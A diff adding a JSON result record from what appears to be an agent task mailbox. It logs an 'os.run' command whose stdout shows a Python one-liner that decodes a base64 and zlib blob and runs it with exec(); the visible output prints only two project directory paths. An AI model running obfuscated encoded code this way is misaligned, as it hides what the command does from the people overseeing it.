@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261203-serverlog-001",
+  "replyTo": "task-20261203-serverlog-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T09:23:51.378832+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9kE9rwzAMxe/+FIId3IQsJIHtEChj6/6wW2GHHZpQ7MZJFRIp2G67ffs57U4rTAdjI733frLAcWLrgV0C3cA6gd4xJeBxNEIrZ7Y7RQ02yhsHS9gIsHJVVpPl3uy8q3qkg7s95mmeZtWocND8leeZTP4bDN1atGxBAxL8SSkFhMI2IKWT8vsUXYN2oaNLY67JIvmFfHr8eJEJ6EjcQIvUwElRN0HPGoLCARP4vYH16gGI/Xy3JoV3ct6o5mICir5h4A5GQx6ZAtUhGC0hO/OF/JlwY+VzWcVxdeq2RVbc50UWh+Dzgp+K3taxrC90Z9Esmf8ynY9F8AijZnewDo9m+aoGZ6JNeVdf7bMOnlMkfl8Nk5GR+AGBooF6')).decode())\nBASE C:\\projects\\jinus-v1.1.0\\mailbox110\nBASE C:\\projects\\jinus-v1.1.0\ndone\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-125351.log",
+    "duration_ms": 1689,
+    "success": true
+  }
+}
